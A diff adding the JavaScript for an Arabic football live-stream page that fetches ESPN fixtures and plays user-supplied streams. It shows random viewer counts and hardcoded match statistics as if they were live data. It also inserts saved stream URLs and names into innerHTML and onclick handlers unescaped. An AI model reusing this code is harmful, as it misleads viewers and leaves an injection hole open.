+            'Real Madrid': 'ريال مدريد', 'Barcelona': 'برشلونة', 'Atletico Madrid': 'أتلتيكو مدريد',
+            'Athletic Club': 'أتلتيك بلباو', 'Real Sociedad': 'ريال سوسيداد', 'Real Betis': 'ريال بيتيس',
+            'Villarreal': 'فياريال', 'Valencia': 'فالنسيا', 'Sevilla': 'إشبيلية', 'Girona': 'جيرونا',
+            'Celta Vigo': 'سيلتا فيغو', 'Osasuna': 'أوساسونا', 'Getafe': 'خيتافي', 'Mallorca': 'ريال مايوركا',
+            'Rayo Vallecano': 'رايو فاليكانو', 'Alaves': 'ديبورتيفو ألافيس', 'Espanyol': 'إسبانيول',
+            'Las Palmas': 'لاس بالماس', 'Leganes': 'ليغانيس', 'Real Valladolid': 'بلد الوليد',
+            'Manchester City': 'مانشستر سيتي', 'Liverpool': 'ليفربول', 'Arsenal': 'أرسنال',
+            'Manchester United': 'مانشستر يونايتد', 'Chelsea': 'تشيلسي', 'Tottenham Hotspur': 'توتنهام',
+            'Newcastle United': 'نيوكاسل يونايتد', 'Aston Villa': 'أستون فيلا', 'Bayern Munich': 'بايرن ميونخ',
+            'Borussia Dortmund': 'بوروسيا دورتموند', 'Bayer Leverkusen': 'باير ليفركوزن',
+            'Inter Milan': 'إنتر ميلان', 'AC Milan': 'ميلان', 'Juventus': 'يوفنتوس', 'Napoli': 'نابولي',
+            'AS Roma': 'روما', 'Atalanta': 'أتالانتا', 'Paris Saint-Germain': 'باريس سان جيرمان',
+            'AS Monaco': 'موناكو', 'Marseille': 'أولمبيك مارسيليا', 'Lyon': 'أولمبيك ليون',
+            'Al Hilal': 'الهلال', 'Al Nassr': 'النصر', 'Al Ittihad': 'الاتحاد', 'Al Ahli': 'الأهلي السعودي',
+            'Al Shabab': 'الشباب', 'Al Ettifaq': 'الاتفاق', 'Al Ahly': 'الأهلي المصري',
+            'Zamalek': 'الزمالك', 'Pyramids FC': 'بيراميدز', 'Esperance': 'الترجي التونسي',
+            'Wydad Casablanca': 'الوداد الرياضي', 'Raja Casablanca': 'الرجاء الرياضي',
+            'Mamelodi Sundowns': 'ماميلودي صن داونز', 'CR Belouizdad': 'شباب بلوزداد', 'MC Alger': 'مولودية الجزائر'
+        };
+
+        // حالة التطبيق
+        let matches = [];
+        let customMatches = [];
+        let selectedMatchId = null;
+        let selectedLeague = 'laliga'; // فتح الدوري الإسباني افتراضياً
+        let selectedStatus = 'all';
+        let selectedDateOffset = 0; // 0 = اليوم
+        let searchQuery = '';
+        let hlsInstance = null;
+        let isCinemaMode = false;
+
+        // تهيئة التطبيق عند التحميل
+        window.onload = function() {
+            lucide.createIcons();
+            renderDateSelector();
+            loadCustomMatches();
+            fetchRealMatches(0, false);
+
+            // تفعيل البحث المباشر
+            document.getElementById('searchInput').addEventListener('input', (e) => {
+                searchQuery = e.target.value.trim().toLowerCase();
+                renderMatches();
+            });
+
+            // تحديث تلقائي كل 60 ثانية للمباريات الحية
+            setInterval(() => {
+                if (selectedDateOffset === 0) {
+                    fetchRealMatches(0, false, true);
+                }
+            }, 60000);
+        };
+
+        // ترجمة اسم الفريق للعربية إن وجد
+        function translateTeamName(engName) {
+            if (!engName) return 'فريق';
+            for (const [key, val] of Object.entries(TEAM_ARABIC_NAMES)) {
+                if (engName.toLowerCase().includes(key.toLowerCase())) {
+                    return val;
+                }
+            }
+            return engName;
+        }
+
+        // تنسيق التاريخ بصيغة YYYYMMDD للـ API
+        function getFormattedApiDate(offsetDays) {
+            const d = new Date();
+            d.setDate(d.getDate() + offsetDays);
+            const year = d.getFullYear();
+            const month = String(d.getMonth() + 1).padStart(2, '0');
+            const day = String(d.getDate()).padStart(2, '0');
+            return `${year}${month}${day}`;
+        }
+
+        // توليد شريط اختيار الأيام (أمس، اليوم، غداً، +4 أيام)
+        function renderDateSelector() {
+            const container = document.getElementById('dateSelectorBar');
+            const offsets = [-1, 0, 1, 2, 3, 4, 5];
+            const labels = {
+                '-1': 'أمس',
+                '0': 'اليوم',
+                '1': 'غداً',
+                '2': 'بعد غد'
+            };
+
+            container.innerHTML = offsets.map(offset => {
+                const d = new Date();
+                d.setDate(d.getDate() + offset);
+                const dayName = labels[offset] || d.toLocaleDateString('ar-DZ', { weekday: 'long' });
+                const dateNum = d.toLocaleDateString('ar-DZ', { day: 'numeric', month: 'short' });
+                const isActive = offset === selectedDateOffset;
+
+                if (isActive) {
+                    document.getElementById('todayDateBadge').textContent = `${dayName} • ${dateNum}`;
+                }
+
+                return `
+                    <button onclick="selectDateOffset(${offset})" class="shrink-0 px-4 py-2 rounded-xl border text-xs font-bold transition-all cursor-pointer flex flex-col items-center min-w-[92px] ${
+                        isActive 
+                        ? 'bg-accentGreen border-accentGreen text-white shadow-lg shadow-accentGreen/20' 
+                        : 'bg-bgCard border-borderDark text-gray-300 hover:border-accentGreen/60'
+                    }">
+                        <span>${dayName}</span>
+                        <span class="text-[10px] opacity-80 mt-0.5">${dateNum}</span>
+                    </button>
+                `;
+            }).join('');
+        }
+
+        function selectDateOffset(offset) {
+            selectedDateOffset = offset;
+            renderDateSelector();
+            fetchRealMatches(offset, true);
+        }
+
+        // جلب المباريات الحقيقية من ESPN Public API
+        async function fetchRealMatches(offsetDays = 0, showNotify = false, silentRefresh = false) {
+            const grid = document.getElementById('matchesGrid');
+            if (!silentRefresh) {
+                grid.innerHTML = `
+                    <div class="col-span-full bg-bgCard border border-borderDark rounded-2xl p-10 text-center space-y-3">
+                        <div class="w-10 h-10 border-4 border-accentGreen border-t-transparent rounded-full animate-spin mx-auto"></div>
+                        <p class="text-sm font-bold text-white">جاري جلب جدول المباريات الحقيقي والنتائج المباشرة...</p>
+                        <p class="text-xs text-gray-400">يتم تحديث المواعيد بتوقيت الجزائر المحلي</p>
+                    </div>
+                `;
+            }
+
+            const dateStr = getFormattedApiDate(offsetDays);
+            const fetchedList = [];
+
+            try {
+                const requests = LEAGUES_CONFIG.map(async (league) => {
+                    try {
+                        const res = await fetch(`https://site.api.espn.com/apis/site/v2/sports/soccer/${league.slug}/scoreboard?dates=${dateStr}`);
+                        if (!res.ok) return [];
+                        const data = await res.json();
+                        if (!data.events) return [];
+
+                        return data.events.map(ev => {
+                            const comp = ev.competitions[0];
+                            const homeComp = comp.competitors.find(c => c.homeAway === 'home') || comp.competitors[0];
+                            const awayComp = comp.competitors.find(c => c.homeAway === 'away') || comp.competitors[1];
+
+                            const state = ev.status.type.state; // 'pre', 'in', 'post'
+                            let status = 'upcoming';
+                            if (state === 'in') status = 'live';
+                            else if (state === 'post') status = 'finished';
+
+                            // تحويل وقت المباراة لتوقيت الجزائر (Africa/Algiers)
+                            const matchDate = new Date(ev.date);
+                            const localTime = matchDate.toLocaleTimeString('ar-DZ', {
+                                timeZone: 'Africa/Algiers',
+                                hour: '2-digit',
+                                minute: '2-digit',
+                                hour12: false
+                            });
+
+                            let minuteText = localTime;
+                            if (status === 'live') {
+                                minuteText = ev.status.displayClock ? `${ev.status.displayClock}'` : 'مباشر';
+                            } else if (status === 'finished') {
+                                minuteText = 'انتهت';
+                            }
+
+                            const homeNameAr = translateTeamName(homeComp.team.displayName);
+                            const awayNameAr = translateTeamName(awayComp.team.displayName);
+
+                            // استخراج أبرز الأحداث (الأهداف والبطاقات) إن وجدت
+                            const events = (comp.details || []).slice(0, 5).map(det => {
+                                const min = det.clock ? det.clock.displayValue : '';
+                                const player = det.athletesInvolved && det.athletesInvolved[0] ? det.athletesInvolved[0].displayName : '';
+                                const isGoal = det.scoringPlay;
+                                const isRed = det.redCard;
+                                return {
+                                    min,
+                                    text: `${isGoal ? '⚽ هدف' : isRed ? '🟥 طرد' : '🟨 بطاقة'} - ${player}`
+                                };
+                            });
+
+                            return {
+                                id: ev.id,
+                                league: league.key,
+                                leagueName: league.name,
+                                status: status,
+                                time: localTime,
+                                minute: minuteText,
+                                homeTeam: homeNameAr,
+                                awayTeam: awayNameAr,
+                                homeScore: parseInt(homeComp.score || '0', 10),
+                                awayScore: parseInt(awayComp.score || '0', 10),
+                                homeLogo: homeComp.team.logo || 'https://placehold.co/64x64/1C2433/FFFFFF?text=H',
+                                awayLogo: awayComp.team.logo || 'https://placehold.co/64x64/1C2433/FFFFFF?text=A',
+                                channel: league.channel,
+                                commentator: league.commentator,
+                                viewers: status === 'live' ? Math.floor(25000 + Math.random() * 45000).toLocaleString() : '—',
+                                servers: [
+                                    { name: "سيرفر 1 (FHD)", url: DEMO_STREAMS.fhd },
+                                    { name: "سيرفر 2 (HD)", url: DEMO_STREAMS.hd },
+                                    { name: "سيرفر 3 (SD)", url: DEMO_STREAMS.sd },
+                                    { name: "احتياطي", url: DEMO_STREAMS.backup }
+                                ],
+                                stats: {
+                                    possession: [52, 48],
+                                    shots: [status === 'upcoming' ? 0 : 11, status === 'upcoming' ? 0 : 9],
+                                    shotsOnTarget: [status === 'upcoming' ? 0 : 5, status === 'upcoming' ? 0 : 4],
+                                    corners: [status === 'upcoming' ? 0 : 6, status === 'upcoming' ? 0 : 5]
+                                },
+                                events: events.length > 0 ? events : [
+                                    { min: localTime, text: status === 'upcoming' ? `موعد انطلاق اللقاء الساعة ${localTime} بتوقيت الجزائر` : 'تغطية حية ومباشرة لأحداث المباراة' }
+                                ],
+                                lineup: [
+                                    `تشكيلة ${homeNameAr} الرسمية`,
+                                    `تشكيلة ${awayNameAr} الرسمية`,
+                                    `ملعب اللقاء: ${comp.venue ? comp.venue.fullName : 'الملعب الرسمي'}`
+                                ]
+                            };
+                        });
+                    } catch (e) {
+                        return [];
+                    }
+                });
+
+                const results = await Promise.all(requests);
+                results.forEach(arr => fetchedList.push(...arr));
+
+                // ترتيب المباريات: المباشرة أولاً، ثم القادمة حسب الوقت، ثم المنتهية
+                const orderMap = { live: 1, upcoming: 2, finished: 3 };
+                fetchedList.sort((a, b) => {
+                    if (orderMap[a.status] !== orderMap[b.status]) {
+                        return orderMap[a.status] - orderMap[b.status];
+                    }
+                    return a.time.localeCompare(b.time);
+                });
+
+                matches = [...customMatches, ...fetchedList];
+                renderMatches();
+
+                // اختيار أول مباراة تلقائياً عند التحميل الأول
+                if (!selectedMatchId && matches.length > 0) {
+                    const preferredMatch = matches.find(m => m.league === selectedLeague && m.status === 'live')
+                        || matches.find(m => m.league === selectedLeague)
+                        || matches.find(m => m.status === 'live')
+                        || matches[0];
+                    selectMatch(preferredMatch.id, false);
+                }
+
+                if (showNotify) {
+                    showToast(`تم تحديث الجدول: ${fetchedList.length} مباراة حقيقية`, 'success');
+                }
+            } catch (err) {
+                console.error(err);
+                matches = [...customMatches];
+                renderMatches();
+                showToast('تعذر الاتصال بخادم المباريات، تحقق من الإنترنت', 'error');
+            }
+        }
+
+        // تحميل القنوات المخصصة المحفوظة في LocalStorage
+        function loadCustomMatches() {
+            const saved = localStorage.getItem('koora_custom_matches');
+            if (saved) {
+                try {
+                    customMatches = JSON.parse(saved);
+                } catch (e) {
+                    customMatches = [];
+                }
+            }
+        }
+
+        // اختيار مباراة وتشغيلها في المشغل
+        function selectMatch(matchId, scrollToPlayer = true) {
+            const match = matches.find(m => m.id === matchId);
+            if (!match) return;
+
+            selectedMatchId = matchId;
+
+            // تحديث بيانات الهيدر فوق المشغل
+            document.getElementById('currentMatchTitle').textContent = `${match.homeTeam} 🆚 ${match.awayTeam}`;
+            document.getElementById('currentMatchMeta').innerHTML = `
+                <span>${match.leagueName}</span> • <span>المعلق: ${match.commentator}</span> • <span>${match.channel}</span>
+            `;
+            document.getElementById('viewerCount').textContent = match.viewers;
+
+            // تحديث شارة الحالة
+            const badge = document.getElementById('playerLiveBadge');
+            if (match.status === 'live') {
+                badge.className = "inline-flex items-center gap-1.5 bg-liveRed/15 text-liveRed border border-liveRed/30 px-3 py-1 rounded-full text-xs font-bold";
+                badge.innerHTML = `<span class="w-2 h-2 rounded-full bg-liveRed live-dot"></span> مباشر الآن (${match.minute})`;
+            } else if (match.status === 'upcoming') {
+                badge.className = "inline-flex items-center gap-1.5 bg-amber-500/15 text-amber-400 border border-amber-500/30 px-3 py-1 rounded-full text-xs font-bold";
+                badge.innerHTML = `<i data-lucide="clock" class="w-3.5 h-3.5"></i> تبدأ الساعة ${match.time}`;
+            } else {
+                badge.className = "inline-flex items-center gap-1.5 bg-gray-700/40 text-gray-300 border border-gray-600 px-3 py-1 rounded-full text-xs font-bold";
+                badge.innerHTML = `انتهت المباراة (${match.homeScore} - ${match.awayScore})`;
+            }
+
+            // توليد أزرار السيرفرات
+            const serversContainer = document.getElementById('serversList');
+            serversContainer.innerHTML = match.servers.map((srv, idx) => `
+                <button onclick="switchServer(${idx}, '${srv.url}', '${srv.name}')" 
+                    class="server-btn px-3.5 py-1.5 rounded-xl text-xs font-bold transition-all cursor-pointer border ${idx === 0 ? 'bg-accentGreen text-white border-accentGreen shadow-md shadow-accentGreen/20' : 'bg-bgMain text-gray-300 border-borderDark hover:border-accentGreen'}">
+                    ${srv.name}
+                </button>
+            `).join('');
+
+            // تشغيل السيرفر الأول تلقائياً
+            if (match.servers && match.servers.length > 0) {
+                loadStreamUrl(match.servers[0].url);
+            }
+
+            // تحديث الإحصائيات والتشكيلة
+            updateSidePanel(match);
+            renderMatches();
+            lucide.createIcons();
+
+            if (scrollToPlayer) {
+                document.getElementById('playerSection').scrollIntoView({ behavior: 'smooth', block: 'start' });
+            }
+        }
+
+        // تبديل السيرفر
+        function switchServer(index, url, name) {
+            document.querySelectorAll('.server-btn').forEach((btn, i) => {
+                if (i === index) {
+                    btn.className = "server-btn px-3.5 py-1.5 rounded-xl text-xs font-bold transition-all cursor-pointer border bg-accentGreen text-white border-accentGreen shadow-md shadow-accentGreen/20";
+                } else {
+                    btn.className = "server-btn px-3.5 py-1.5 rounded-xl text-xs font-bold transition-all cursor-pointer border bg-bgMain text-gray-300 border-borderDark hover:border-accentGreen";
+                }
+            });
+            showToast(`تم التحويل إلى ${name}`, 'success');
+            loadStreamUrl(url);
+        }
+
+        // المحرك الذكي لتشغيل جميع أنواع الروابط (M3U8, MP4, YouTube, Iframe)
+        function loadStreamUrl(url) {
+            const videoEl = document.getElementById('hlsVideoPlayer');
+            const iframeEl = document.getElementById('iframeVideoPlayer');
+            const overlay = document.getElementById('playerOverlay');
+
+            if (!url) return;
+
+            overlay.classList.remove('hidden');
+
+            // تنظيف أي مثيل HLS سابق
+            if (hlsInstance) {
+                hlsInstance.destroy();
+                hlsInstance = null;
+            }
+
+            // التحقق مما إذا كان الرابط من YouTube وتحويله لرابط Embed
+            const ytMatch = url.match(/(?:youtube\.com\/(?:watch\?v=|live\/)|youtu\.be\/)([a-zA-Z0-9_-]{11})/);
+            if (ytMatch) {
+                url = `https://www.youtube.com/embed/${ytMatch[1]}?autoplay=1`;
+            }
+
+            const isDirectMedia = url.includes('.m3u8') || url.includes('.mp4') || url.includes('.webm');
+
+            if (isDirectMedia) {
+                iframeEl.classList.add('hidden');
+                iframeEl.src = '';
+                videoEl.classList.remove('hidden');
+
+                if (url.includes('.m3u8') && Hls.isSupported()) {
+                    hlsInstance = new Hls({ enableWorker: true, lowLatencyMode: true });
+                    hlsInstance.loadSource(url);
+                    hlsInstance.attachMedia(videoEl);
+                    hlsInstance.on(Hls.Events.MANIFEST_PARSED, function() {
+                        overlay.classList.add('hidden');
+                        videoEl.play().catch(() => {});
+                    });
+                    hlsInstance.on(Hls.Events.ERROR, function(event, data) {
+                        if (data.fatal) {
+                            overlay.classList.add('hidden');
+                            showToast('تعذر تشغيل هذا الرابط (قد يكون محمياً أو منتهي الصلاحية). جرب سيرفراً آخر.', 'error');
+                        }
+                    });
+                } else if (videoEl.canPlayType('application/vnd.apple.mpegurl') || url.includes('.mp4')) {
+                    videoEl.src = url;
+                    videoEl.onloadeddata = () => overlay.classList.add('hidden');
+                    videoEl.onerror = () => {
+                        overlay.classList.add('hidden');
+                        showToast('حدث خطأ أثناء تحميل الفيديو.', 'error');
+                    };
+                    videoEl.play().catch(() => {});
+                }
+            } else {
+                // تشغيل كـ Iframe Embed
+                videoEl.pause();
+                videoEl.classList.add('hidden');
+                iframeEl.classList.remove('hidden');
+                iframeEl.src = url;
+                setTimeout(() => {
+                    overlay.classList.add('hidden');
+                }, 1200);
+            }
+        }
+
+        // تشغيل رابط خارجي سريع من شريط الإدخال
+        function playQuickUrl() {
+            const input = document.getElementById('quickStreamUrl');
+            const url = input.value.trim();
+            if (!url) {
+                showToast('الرجاء إدخال رابط البث المباشر أولاً', 'error');
+                return;
+            }
+            document.getElementById('currentMatchTitle').textContent = "بث مباشر خارجي مخصص";
+            document.getElementById('currentMatchMeta').textContent = url;
+            showToast('جاري تشغيل الرابط المخصص...', 'success');
+            loadStreamUrl(url);
+        }
+
+        // تشغيل قناة سريعة من شريط القنوات
+        function playBeinChannel(channelName, url) {
+            document.getElementById('currentMatchTitle').textContent = channelName;
+            document.getElementById('currentMatchMeta').innerHTML = `<span>بث مباشر</span> • <span>جودة عالية</span>`;
+            const badge = document.getElementById('playerLiveBadge');
+            badge.className = "inline-flex items-center gap-1.5 bg-purple-600/20 text-purple-300 border border-purple-500/40 px-3 py-1 rounded-full text-xs font-bold";
+            badge.innerHTML = `<span class="w-2 h-2 rounded-full bg-liveRed live-dot"></span> ${channelName}`;
+            
+            showToast(`جاري تشغيل ${channelName}...`, 'success');
+            loadStreamUrl(url);
+            document.getElementById('playerSection').scrollIntoView({ behavior: 'smooth', block: 'start' });
+        }
+
+        // فتح نافذة الإضافة مهيأة لقناة مخصصة
+        function openAddModalWithBein() {
+            openAddModal();
+            document.getElementById('customTitle').value = "قناة رياضية HD";
+            document.getElementById('customCommentator').value = "بث مباشر";
+        }
+
+        // تحديث لوحة الإحصائيات والتشكيلة الجانبية
+        function updateSidePanel(match) {
+            document.getElementById('statTeamHome').textContent = match.homeTeam;
+            document.getElementById('statTeamAway').textContent = match.awayTeam;
+
+            const s = match.stats;
+            const statsData = [
+                { label: 'الاستحواذ على الكرة %', home: s.possession[0], away: s.possession[1], isPercent: true },
+                { label: 'إجمالي التسديدات', home: s.shots[0], away: s.shots[1], isPercent: false },
+                { label: 'التسديدات على المرمى', home: s.shotsOnTarget[0], away: s.shotsOnTarget[1], isPercent: false },
+                { label: 'الضربات الركنية', home: s.corners[0], away: s.corners[1], isPercent: false }
+            ];
+
+            document.getElementById('matchStatsBars').innerHTML = statsData.map(item => {
+                const total = (item.home + item.away) || 1;
+                const homePct = Math.round((item.home / total) * 100);
+                return `
+                    <div class="space-y-1.5">
+                        <div class="flex justify-between text-xs font-bold">
+                            <span class="text-white">${item.home}${item.isPercent ? '%' : ''}</span>
+                            <span class="text-gray-400 font-normal">${item.label}</span>
+                            <span class="text-white">${item.away}${item.isPercent ? '%' : ''}</span>
+                        </div>
+                        <div class="w-full h-2 bg-bgMain rounded-full overflow-hidden flex">
+                            <div class="bg-accentGreen h-full transition-all duration-500" style="width: ${homePct}%"></div>
+                            <div class="bg-sky-500 h-full transition-all duration-500" style="width: ${100 - homePct}%"></div>
+                        </div>
+                    </div>
+                `;
+            }).join('');
+
+            document.getElementById('matchEventsList').innerHTML = match.events.map(ev => `
+                <div class="flex items-center justify-between bg-bgMain/80 px-3 py-2 rounded-lg border border-borderDark">
+                    <span class="text-gray-200">${ev.text}</span>
+                    <span class="text-accentGreen font-bold">${ev.min}</span>
+                </div>
+            `).join('');
+
+            document.getElementById('lineupHomeName').textContent = `${match.homeTeam} (4-3-3)`;
+            document.getElementById('lineupPlayersList').innerHTML = match.lineup.map((player, i) => `
+                <div class="flex items-center gap-2.5 bg-bgMain/70 px-3 py-2 rounded-lg border border-white/5">
+                    <span class="w-5 h-5 rounded-full bg-accentGreen/20 text-accentGreen text-[10px] font-bold flex items-center justify-center">${i + 1}</span>
+                    <span class="text-gray-200 font-medium">${player}</span>
+                </div>
+            `).join('');
+        }
+
+        // عرض بطاقات المباريات بناءً على الفلاتر
+        function renderMatches() {
+            const grid = document.getElementById('matchesGrid');
+
+            const filtered = matches.filter(m => {
+                const matchLeague = selectedLeague === 'all' || m.league === selectedLeague;
+                const matchStatus = selectedStatus === 'all' || m.status === selectedStatus;
+                const matchSearch = !searchQuery || 
+                    m.homeTeam.toLowerCase().includes(searchQuery) ||
+                    m.awayTeam.toLowerCase().includes(searchQuery) ||
+                    m.leagueName.toLowerCase().includes(searchQuery) ||
+                    m.commentator.toLowerCase().includes(searchQuery);
+                return matchLeague && matchStatus && matchSearch;
+            });
+
+            if (filtered.length === 0) {
+                grid.innerHTML = `
+                    <div class="col-span-full bg-bgCard border border-borderDark rounded-2xl p-10 text-center space-y-2">
+                        <i data-lucide="search-x" class="w-10 h-10 text-gray-500 mx-auto"></i>
+                        <h3 class="text-base font-bold text-white">لا توجد مباريات مطابقة للبحث</h3>
+                        <p class="text-xs text-gray-400">جرب تغيير البطولة أو اختيار يوم آخر من شريط التواريخ في الأعلى.</p>
+                    </div>
+                `;
+                lucide.createIcons();
+                return;
+            }
+
+            grid.innerHTML = filtered.map(m => {
+                const isSelected = m.id === selectedMatchId;
+                
+                let statusBadge = '';
+                let centerScore = '';
+
+                if (m.status === 'live') {
+                    statusBadge = `<span class="inline-flex items-center gap-1.5 bg-liveRed/15 text-liveRed border border-liveRed/30 px-2.5 py-0.5 rounded-full text-[11px] font-bold"><span class="w-1.5 h-1.5 rounded-full bg-liveRed live-dot"></span> مباشر ${m.minute}</span>`;
+                    centerScore = `
+                        <div class="flex items-center gap-3">
+                            <span class="text-2xl font-black text-white">${m.homeScore}</span>
+                            <span class="text-xs text-gray-500 font-bold">-</span>
+                            <span class="text-2xl font-black text-white">${m.awayScore}</span>
+                        </div>
+                    `;
+                } else if (m.status === 'upcoming') {
+                    statusBadge = `<span class="inline-flex items-center gap-1 bg-amber-500/15 text-amber-400 border border-amber-500/30 px-2.5 py-0.5 rounded-full text-[11px] font-bold">لم تبدأ</span>`;
+                    centerScore = `
+                        <div class="bg-bgMain border border-borderDark px-3.5 py-1.5 rounded-xl text-center">
+                            <span class="block text-sm font-extrabold text-accentGreen">${m.time}</span>
+                            <span class="block text-[10px] text-gray-400">بتوقيت الجزائر</span>
+                        </div>
+                    `;
+                } else {
+                    statusBadge = `<span class="inline-flex items-center gap-1 bg-gray-700/40 text-gray-400 border border-gray-600/50 px-2.5 py-0.5 rounded-full text-[11px] font-bold">انتهت</span>`;
+                    centerScore = `
+                        <div class="flex items-center gap-3 opacity-80">
+                            <span class="text-xl font-black text-gray-300">${m.homeScore}</span>
+                            <span class="text-xs text-gray-500 font-bold">-</span>
+                            <span class="text-xl font-black text-gray-300">${m.awayScore}</span>
+                        </div>
+                    `;
+                }
+
+                return `
+                    <div onclick="selectMatch('${m.id}')" 
+                        class="group bg-bgCard hover:bg-bgCardHover border ${isSelected ? 'border-accentGreen ring-1 ring-accentGreen/40' : 'border-borderDark'} rounded-2xl p-4 transition-all cursor-pointer flex flex-col justify-between gap-4 relative overflow-hidden">
+                        
+                        <!-- رأس البطاقة: البطولة والحالة -->
+                        <div class="flex items-center justify-between text-xs border-b border-borderDark/70 pb-2.5">
+                            <span class="font-bold text-gray-300 flex items-center gap-1.5">
+                                <span class="w-2 h-2 rounded-full bg-accentGreen"></span>
+                                ${m.leagueName}
+                            </span>
+                            ${statusBadge}
+                        </div>
+
+                        <!-- وسط البطاقة: الفريقان والنتيجة -->
+                        <div class="grid grid-cols-3 items-center gap-2 py-1">
+                            <div class="flex flex-col items-center text-center gap-2">
+                                <img src="${m.homeLogo}" alt="${m.homeTeam}" class="w-12 h-12 rounded-full object-contain bg-bgMain p-1.5 border border-borderDark" onerror="this.src='https://placehold.co/64x64/1C2433/FFFFFF?text=H'">
+                                <span class="text-xs sm:text-sm font-bold text-white line-clamp-1">${m.homeTeam}</span>
+                            </div>
+
+                            <div class="flex flex-col items-center justify-center">
+                                ${centerScore}
+                            </div>
+
+                            <div class="flex flex-col items-center text-center gap-2">
+                                <img src="${m.awayLogo}" alt="${m.awayTeam}" class="w-12 h-12 rounded-full object-contain bg-bgMain p-1.5 border border-borderDark" onerror="this.src='https://placehold.co/64x64/1C2433/FFFFFF?text=A'">
+                                <span class="text-xs sm:text-sm font-bold text-white line-clamp-1">${m.awayTeam}</span>
+                            </div>
+                        </div>
+
+                        <!-- ذيل البطاقة: القناة والمعلق وزر المشاهدة -->
+                        <div class="flex items-center justify-between pt-2.5 border-t border-borderDark/70 text-[11px] text-gray-400">
+                            <div class="flex items-center gap-3 truncate">
+                                <span class="flex items-center gap-1 truncate"><i data-lucide="tv" class="w-3.5 h-3.5 text-accentGreen"></i> ${m.channel}</span>
+                                <span class="hidden sm:flex items-center gap-1 truncate"><i data-lucide="mic" class="w-3.5 h-3.5 text-gray-400"></i> ${m.commentator}</span>
+                            </div>
+                            <span class="inline-flex items-center gap-1 font-bold text-accentGreen group-hover:translate-x-[-2px] transition-transform shrink-0">
+                                <span>${isSelected ? 'قيد التشغيل' : 'شاهد الآن'}</span>
+                                <i data-lucide="play-circle" class="w-4 h-4"></i>
+                            </span>
+                        </div>
+                    </div>
+                `;
+            }).join('');
+
+            lucide.createIcons();
+        }
+
+        // الانتقال المباشر للدوري الإسباني
+        function focusLaLiga() {
+            setLeagueFilter('laliga');
+            setStatusFilter('all');
+            const laligaMatch = matches.find(m => m.league === 'laliga');
+            if (laligaMatch) {
+                selectMatch(laligaMatch.id, false);
+            }
+            document.getElementById('matchesGrid').scrollIntoView({ behavior: 'smooth', block: 'start' });
+            showToast('تم عرض جدول مباريات الدوري الإسباني (LaLiga)', 'success');
+        }
+
+        // تغيير فلتر البطولة
+        function setLeagueFilter(league) {
+            selectedLeague = league;
+            document.querySelectorAll('.league-tab-btn').forEach(btn => {
+                if (btn.dataset.league === league) {
+                    btn.className = "league-tab-btn shrink-0 px-4 py-2.5 rounded-xl text-xs font-bold bg-white text-bgMain transition-all cursor-pointer shadow-md";
+                } else {
+                    btn.className = "league-tab-btn shrink-0 px-4 py-2.5 rounded-xl text-xs font-bold bg-bgCard border border-borderDark text-gray-300 hover:border-accentGreen transition-all cursor-pointer";
+                }
+            });
+            renderMatches();
+        }
+
+        // تغيير فلتر الحالة
+        function setStatusFilter(status) {
+            selectedStatus = status;
+            document.querySelectorAll('.status-filter-btn').forEach(btn => {
+                if (btn.dataset.status === status) {
+                    btn.className = "status-filter-btn px-3 py-1.5 rounded-lg text-xs font-bold bg-accentGreen text-white transition-all cursor-pointer";
+                } else {
+                    btn.className = "status-filter-btn px-3 py-1.5 rounded-lg text-xs font-bold text-gray-400 hover:text-white transition-all cursor-pointer";
+                }
+            });
+            renderMatches();
+        }
+
+        // تبديل تبويبات العمود الجانبي
+        function switchSideTab(tabName) {
+            ['stats', 'lineup', 'chat'].forEach(t => {
+                const btn = document.getElementById(`tabBtn-${t}`);
+                const content = document.getElementById(`sideContent-${t}`);
+                if (t === tabName) {
+                    btn.className = "side-tab-btn py-3.5 text-xs font-bold text-accentGreen border-b-2 border-accentGreen flex items-center justify-center gap-1.5 cursor-pointer";
+                    content.classList.remove('hidden');
+                } else {
+                    btn.className = "side-tab-btn py-3.5 text-xs font-bold text-gray-400 hover:text-white flex items-center justify-center gap-1.5 cursor-pointer";
+                    content.classList.add('hidden');
+                }
+            });
+        }
+
+        // إرسال رسالة في دردشة الجمهور
+        function sendChatMessage(e) {
+            e.preventDefault();
+            const input = document.getElementById('chatInput');
+            const text = input.value.trim();
+            if (!text) return;
+
+            const container = document.getElementById('chatMessages');
+            const msgEl = document.createElement('div');
+            msgEl.className = "bg-accentGreen/10 p-2.5 rounded-xl border border-accentGreen/30";
+            msgEl.innerHTML = `<span class="font-bold text-accentGreen">أنت:</span> <span class="text-white">${escapeHtml(text)}</span>`;
+            container.appendChild(msgEl);
+            container.scrollTop = container.scrollHeight;
+            input.value = '';
+        }
+
+        // وضع السينما
+        function toggleCinemaMode() {
+            isCinemaMode = !isCinemaMode;
+            const wrapper = document.getElementById('mainWrapper');
+            const playerCol = document.getElementById('playerColumn');
+            const statsCol = document.getElementById('statsColumn');
+            const videoCont = document.getElementById('videoContainer');
+
+            if (isCinemaMode) {
+                wrapper.classList.add('cinema-mode-container');
+                playerCol.classList.replace('lg:col-span-8', 'lg:col-span-12');
+                statsCol.classList.replace('lg:col-span-4', 'lg:col-span-12');
+                videoCont.classList.add('cinema-mode-player');
+                showToast('تم تفعيل وضع السينما', 'success');
+            } else {
+                wrapper.classList.remove('cinema-mode-container');
+                playerCol.classList.replace('lg:col-span-12', 'lg:col-span-8');
+                statsCol.classList.replace('lg:col-span-12', 'lg:col-span-4');
+                videoCont.classList.remove('cinema-mode-player');
+            }
+        }
+
+        // نافذة إضافة قناة مخصصة
+        function openAddModal() {
+            const modal = document.getElementById('addChannelModal');
+            modal.classList.remove('hidden');
+            modal.classList.add('flex');
+        }
+
+        function closeAddModal() {
+            const modal = document.getElementById('addChannelModal');
+            modal.classList.add('hidden');
+            modal.classList.remove('flex');
+        }
+
+        function saveCustomMatch(e) {
+            e.preventDefault();
+            const title = document.getElementById('customTitle').value.trim();
+            const home = document.getElementById('customHome').value.trim() || title;
+            const away = document.getElementById('customAway').value.trim() || "بث مباشر";
+            const url = document.getElementById('customUrl').value.trim();
+            const commentator = document.getElementById('customCommentator').value.trim() || "بث مخصص";
+
+            const newMatch = {
+                id: 'custom-' + Date.now(),
+                league: 'custom',
+                leagueName: 'قنواتي المضافة',
+                status: 'live',
+                time: 'الآن',
+                minute: 'LIVE',
+                homeTeam: home,
+                awayTeam: away,
+                homeScore: 0,
+                awayScore: 0,
+                homeLogo: 'https://placehold.co/64x64/10B981/FFFFFF?text=TV',
+                awayLogo: 'https://placehold.co/64x64/1C2433/10B981?text=HD',
+                channel: title,
+                commentator: commentator,
+                viewers: '1,240',
